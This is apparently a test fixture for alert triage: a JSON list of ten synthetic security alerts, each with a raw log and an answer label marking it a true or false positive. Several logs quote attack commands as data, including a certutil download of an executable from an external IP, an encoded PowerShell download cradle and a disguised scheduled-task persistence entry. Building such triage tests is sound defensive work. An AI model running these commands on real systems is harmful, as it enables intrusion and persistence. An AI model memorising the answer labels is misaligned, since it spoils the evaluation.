@@ -1,0 +1,122 @@
+[
+  {
+    "id": "ALERT-001",
+    "timestamp": "2026-08-20T03:14:22Z",
+    "source": "IDS",
+    "signature": "ET SCAN Nmap Scripting Engine User-Agent Detected",
+    "src_ip": "203.0.113.55",
+    "dest_ip": "10.10.4.12",
+    "dest_asset": "asset-web-01",
+    "raw_log": "GET /robots.txt HTTP/1.1 User-Agent: Mozilla/5.0 Nmap Scripting Engine",
+    "ground_truth": "false_positive",
+    "ground_truth_reason": "Known internal vulnerability scanner (authorized weekly scan) hitting a public endpoint."
+  },
+  {
+    "id": "ALERT-002",
+    "timestamp": "2026-08-20T04:02:10Z",
+    "source": "EDR",
+    "signature": "Suspicious PowerShell Encoded Command Execution",
+    "src_ip": "10.10.2.31",
+    "dest_ip": "10.10.2.31",
+    "dest_asset": "asset-finance-ws-07",
+    "raw_log": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA...",
+    "ground_truth": "true_positive",
+    "ground_truth_reason": "Base64-encoded PowerShell IEX download cradle on a finance workstation, matches known IOC C2 domain in threat intel feed."
+  },
+  {
+    "id": "ALERT-003",
+    "timestamp": "2026-08-20T05:47:55Z",
+    "source": "SIEM",
+    "signature": "Multiple Failed Logins Followed By Success",
+    "src_ip": "198.51.100.20",
+    "dest_ip": "10.10.1.5",
+    "dest_asset": "asset-vpn-gateway",
+    "raw_log": "auth: 14 failed attempts for user jsmith from 198.51.100.20 in 60s, then 1 success",
+    "ground_truth": "true_positive",
+    "ground_truth_reason": "Classic brute-force pattern followed by success; source IP not in employee travel/VPN allowlist."
+  },
+  {
+    "id": "ALERT-004",
+    "timestamp": "2026-08-20T06:10:03Z",
+    "source": "EDR",
+    "signature": "New Scheduled Task Created",
+    "src_ip": "10.10.3.44",
+    "dest_ip": "10.10.3.44",
+    "dest_asset": "asset-it-admin-ws-02",
+    "raw_log": "schtasks /create /tn \"WindowsUpdateCheck\" /tr C:\\Windows\\Temp\\upd.exe /sc daily",
+    "ground_truth": "true_positive",
+    "ground_truth_reason": "Scheduled task disguised as Windows Update pointing to a binary in Temp folder; classic persistence technique, no legitimate change ticket."
+  },
+  {
+    "id": "ALERT-005",
+    "timestamp": "2026-08-20T07:33:41Z",
+    "source": "IDS",
+    "signature": "ET POLICY Outdated TLS Version Detected",
+    "src_ip": "10.10.5.9",
+    "dest_ip": "203.0.113.90",
+    "dest_asset": "asset-legacy-printer-svc",
+    "raw_log": "TLS handshake using TLSv1.0 to external vendor endpoint",
+    "ground_truth": "false_positive",
+    "ground_truth_reason": "Legacy printer service known to use outdated TLS to a whitelisted vendor; policy violation, not an active threat."
+  },
+  {
+    "id": "ALERT-006",
+    "timestamp": "2026-08-20T08:02:18Z",
+    "source": "SIEM",
+    "signature": "Large Outbound Data Transfer",
+    "src_ip": "10.10.6.21",
+    "dest_ip": "198.51.100.77",
+    "dest_asset": "asset-hr-db-server",
+    "raw_log": "outbound transfer 4.2GB from HR database server to unrecognized external IP over port 443, outside business hours",
+    "ground_truth": "true_positive",
+    "ground_truth_reason": "Large after-hours exfiltration-pattern transfer from a sensitive HR database to an IP with no business justification."
+  },
+  {
+    "id": "ALERT-007",
+    "timestamp": "2026-08-20T09:15:00Z",
+    "source": "EDR",
+    "signature": "Office Macro Spawned Child Process",
+    "src_ip": "10.10.2.60",
+    "dest_ip": "10.10.2.60",
+    "dest_asset": "asset-sales-ws-14",
+    "raw_log": "WINWORD.EXE spawned cmd.exe /c whoami && certutil -urlcache -split -f http://198.51.100.201/x.exe",
+    "ground_truth": "true_positive",
+    "ground_truth_reason": "Malicious macro pattern using certutil to download a payload from an external IP; classic initial-access technique."
+  },
+  {
+    "id": "ALERT-008",
+    "timestamp": "2026-08-20T10:44:12Z",
+    "source": "IDS",
+    "signature": "ET INFO Suspicious User-Agent Curl",
+    "src_ip": "10.10.7.3",
+    "dest_ip": "10.10.7.200",
+    "dest_asset": "asset-internal-api-gw",
+    "raw_log": "User-Agent: curl/8.4.0 hitting internal health-check endpoint every 30s",
+    "ground_truth": "false_positive",
+    "ground_truth_reason": "Internal monitoring service uses curl for scheduled health checks; documented in asset inventory as expected behavior."
+  },
+  {
+    "id": "ALERT-009",
+    "timestamp": "2026-08-20T11:05:37Z",
+    "source": "SIEM",
+    "signature": "Privilege Escalation: New Domain Admin Added",
+    "src_ip": "10.10.1.18",
+    "dest_ip": "10.10.1.2",
+    "dest_asset": "asset-dc-01",
+    "raw_log": "user 'svc_backup' added to Domain Admins group by user 'jsmith' outside change window",
+    "ground_truth": "true_positive",
+    "ground_truth_reason": "Service account added to Domain Admins outside an approved change window is a high-severity privilege escalation pattern, especially combined with ALERT-003's suspicious login for the same user."
+  },
+  {
+    "id": "ALERT-010",
+    "timestamp": "2026-08-20T12:20:59Z",
+    "source": "EDR",
+    "signature": "Unusual Process: Ambiguous Admin Tool Usage",
+    "src_ip": "10.10.3.9",
+    "dest_ip": "10.10.3.9",
+    "dest_asset": "asset-it-admin-ws-05",
+    "raw_log": "psexec.exe used by user 'mrivera' to remotely execute ipconfig on asset-web-01, ticket ref: CHG-4471 present",
+    "ground_truth": "false_positive",
+    "ground_truth_reason": "Hard/ambiguous case: PsExec is a legitimate dual-use admin tool. A linked, valid change ticket (CHG-4471) confirms authorized use, but a naive agent without tool-lookup context could easily flag this as malicious lateral movement."
+  }
+]
